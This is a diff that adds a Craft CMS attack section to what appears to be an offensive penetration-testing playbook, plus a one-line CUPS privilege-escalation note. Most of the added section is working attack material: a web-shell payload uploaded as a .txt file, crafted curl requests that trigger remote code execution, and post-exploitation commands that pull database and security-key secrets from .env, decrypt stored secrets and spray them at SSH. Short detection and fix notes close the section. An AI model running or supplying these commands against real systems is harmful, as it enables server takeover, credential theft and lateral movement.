@@ -1198,6 +1198,75 @@ nc -lvnp <ATTACKER_PORT>
 
 ---
 
+## Phase 7c: Craft CMS
+
+```bash
+# Fingerprint — CP lives under the cpTrigger (default /admin); edition+version in the System Report
+curl -sI http://<TARGET>/admin | grep -iE 'x-powered-by|location'        # X-Powered-By: Craft CMS
+# authenticated: /admin/utilities/system-report -> "Solo 5.x.y", plugins, modules\<name>\Module
+```
+
+### 7c.1 Pre-auth RCE — CVE-2025-32432 (<= 3.9.14 / 4.14.14 / 5.6.16)
+
+```bash
+searchsploit --cve 2025-32432                    # 52525.py — generate-transform + PhpManager, poisons /tmp/sess_<PHPSESSID>
+python3 52525.py -u http://<TARGET> -c id
+# "Failed to obtain PHPSESSID" = DB-backed sessions -> session-file poison impossible, move on
+# authenticated generate-transform returning "Invalid transform handle" = patched build
+```
+
+### 7c.2 Authenticated RCE — CVE-2026-86732 (< 5.10.12, any CP user)
+
+`normalizeTransform()` does `Craft::createObject(['class'=>ImageTransform::class, ...$transform])`, so a
+request-supplied `class` wins; `Component::cleanseConfig()` strips only `as `/`on ` keys. Any CP account that
+can reach the asset index (even only *Temporary Uploads*) can instantiate `yii\rbac\PhpManager`, whose
+`init()` does `require $itemFile`.
+
+```bash
+# 1. payload file Craft won't re-encode or reject (.php is extension-blocked; .txt is not)
+#    die() is required: the request ends in a TypeError and the error handler discards buffered output
+printf '<?php echo "@@S@@"; system($_GET["c"]." 2>&1"); echo "@@E@@"; die(); ?>' > p.txt
+curl -s -b cj -X POST http://<TARGET>/index.php -H 'Accept: application/json' -H 'X-Requested-With: XMLHttpRequest' \
+  -F action=assets/upload -F CRAFT_CSRF_TOKEN=<CSRF> -F folderId=<TEMP_FOLDER_ID> -F assets-upload=@p.txt
+# temp uploads land at <webroot>/storage/runtime/assets/tempuploads/user_<USER_ID>/p.txt
+# TEMP_FOLDER_ID = data-criteria '{"folderId":N}' on the "temp" source in /admin/assets
+
+# 2. trigger — MUST be a CP route (/admin/actions/...), form-encoded, source=temp, AND criteria[limit]
+curl -s -b cj -X POST 'http://<TARGET>/admin/actions/element-indexes/get-elements?c=id' \
+  -H 'Accept: application/json' -H 'X-Requested-With: XMLHttpRequest' -H 'X-CSRF-Token: <CSRF>' \
+  --data-urlencode 'context=index' --data-urlencode 'elementType=craft\elements\Asset' \
+  --data-urlencode 'source=temp' --data-urlencode 'criteria[limit]=50' \
+  --data-urlencode 'criteria[withTransforms][0][class]=yii\rbac\PhpManager' \
+  --data-urlencode 'criteria[withTransforms][0][itemFile]=<WEBROOT>/storage/runtime/assets/tempuploads/user_<USER_ID>/p.txt'
+```
+
+> **Gotchas that each look like "not vulnerable":**
+> - `/index.php?action=element-indexes/...` → `Request must be a control panel request`; use `/admin/actions/...`.
+> - Transforms are only normalized in `AssetQuery::afterPopulate()` — no returned assets, no trigger.
+>   `volume:<x>` sources are empty if the user lacks `viewAssets`; the `temp` source always holds their own uploads.
+> - Without `criteria[limit]`, `Asset::indexElements()` returns `[]` before querying (`count([]) === (int)null`) →
+>   "Nothing yet." even though `count-elements` reports the assets. Use `count-elements` to tell the two apart.
+> - `PhpManager::load()` is `is_file() ? require : []` — a wrong `itemFile` path fails **silently** (clean 200).
+>   A 500 means the class was instantiated; probe with a real file before blaming the gadget.
+> - Netscape cookie jars mark Craft session cookies `#HttpOnly_` — naive parsers drop them → `Login Required`.
+
+### 7c.3 Post-exploitation — reversible secrets
+
+```bash
+grep -E 'SECURITY_KEY|DB_' <WEBROOT>/.env                       # CRAFT_SECURITY_KEY + DB creds
+# plugins/modules often store "encrypted" secrets in their own tables, keyed on CRAFT_SECURITY_KEY
+grep -rn 'decryptByKey\|encryptByKey' <WEBROOT>/modules <WEBROOT>/plugins 2>/dev/null
+php -r 'require "<WEBROOT>/vendor/autoload.php"; require "<WEBROOT>/vendor/yiisoft/yii2/Yii.php";
+  echo (new yii\base\Security)->decryptByKey(base64_decode("<BLOB>"), "<CRAFT_SECURITY_KEY>");'
+# then spray the plaintext at SSH for every /etc/passwd shell user — service creds are often OS creds
+```
+
+> **Detection:** `element-indexes/get-elements` POSTs carrying `criteria[withTransforms]` with a `class` key;
+> `.txt` uploads to temporary uploads followed by a 500 on the asset index; `php-fpm` spawning `sh`.
+> **Fix:** upgrade to ≥ 5.10.12 / ≥ 5.6.17 (32432); keep integration secrets out of the app DB.
+
+---
+
 ## Phase 8: Atlassian Confluence
 
 ### Enumeration
@@ -5235,6 +5304,7 @@ nmap -sU -p 631 <TARGET>
 
 # Confirm CUPS version
 curl -s http://<TARGET>:631/ | grep -iE 'CUPS|version'
+# cupsd <= 2.4.16 running as root, even loopback-only → local privesc CVE-2026-34990 (fixed 2.4.17)
 lpstat -r 2>/dev/null    # from a shell on target
 
 # Exploitation with evil-cups (https://github.com/IppSec/evil-cups)
